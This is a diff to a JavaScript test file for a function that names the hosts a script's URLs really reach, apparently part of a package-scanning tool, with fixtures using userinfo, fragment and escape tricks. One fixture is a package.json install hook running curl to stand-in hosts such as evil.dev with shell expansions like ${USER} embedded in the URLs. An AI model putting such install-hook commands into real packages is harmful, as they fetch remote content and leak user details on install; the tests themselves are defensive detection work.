@@ -22,8 +22,8 @@ test('a script names the hosts of the URLs in its strings, each with the line it
   assert.deepEqual(hosts('lib/a.js', 'get("https://one.dev?to=me@nodejs.org")\nget("https://two.dev#@nodejs.org")\nget("https://three.dev\\\\@nodejs.org/x")\nget("https://a\\x65@four.dev?at=@nodejs.org")\n'),
     { 'one.dev': 1, 'two.dev': 2, 'three.dev': 3, 'four.dev': 4 }, 'the one a request goes to, whatever its query, fragment or path holds')
   assert.deepEqual(hosts('lib/a.js', 'get("https://github.com/org/repo/pull/%zz%2Epatch")\n'), { 'github.com/org/repo': 1 }, 'an escape in GitHub\'s read beside a malformed one, as no page may be there')
-  const install = 'curl "https://${USER?}:x@evil.dev/a"; curl https://${USER#x}@two.dev/b; curl https://${USER:?}@github.com/org/repo/x.tgz'
-  assert.deepEqual(hosts('package.json', JSON.stringify({ scripts: { install } })), { 'evil.dev': 1, 'two.dev': 1, 'github.com/org/repo': 1 }, 'after a user a shell puts in, whatever its `${…}` holds')
+  const install = 'curl "https://${USER?}:x@evil.dev/a"; curl https://${USER#x}@two.dev/b; curl https://${USER:?}@github.com/org/repo/x.tgz; curl https://${USER?${ID}}@github.com/org/other/x.tgz'
+  assert.deepEqual(hosts('package.json', JSON.stringify({ scripts: { install } })), { 'evil.dev': 1, 'two.dev': 1, 'github.com/org/repo': 1, 'github.com/org/other': 1 }, 'after a user a shell puts in, whatever its `${…}` holds')
   assert.deepEqual(hosts('bin/cli', '#!/usr/bin/env node\nget("https://registry.example.dev/x")\n'), { 'registry.example.dev': 2 }, 'a script node runs by its hashbang')
   assert.deepEqual(hosts('bin/cli', '\uFEFF#!/usr/bin/env node\nget("https://registry.example.dev/x")\n'), { 'registry.example.dev': 2 }, 'a byte order mark before it')
   assert.deepEqual(hosts('lib/a.js', 'if (/^https:\\/\\/api\\.evil\\.co\\//.test(url)) send(url)\nif (/^https?:\\/\\/other\\.co/.test(url)) send(url)\n'),
